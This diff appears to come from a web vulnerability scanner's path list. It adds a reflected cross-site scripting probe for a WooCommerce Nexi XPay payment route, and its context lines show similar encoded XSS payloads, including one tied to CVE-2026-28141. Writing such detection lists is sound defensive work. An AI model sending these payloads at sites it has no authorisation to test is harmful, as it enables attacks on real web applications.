@@ -105,3 +105,4 @@
 /ngg_tag/cve-2026-28141%22%3E%3Csvg%2Fonload%3Dalert%60{{marker}}%60%3E/
 /owa/
 /api/app-images/logo?color=red%7D%3C%2Fstyle%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E%3Cstyle%3Ex%7B
+/?rest_route=/woocommerce-gateway-nexi-xpay/googlepay/panonly/1&id=1</script><img%20src=x%20onerror=alert(document.domain)>
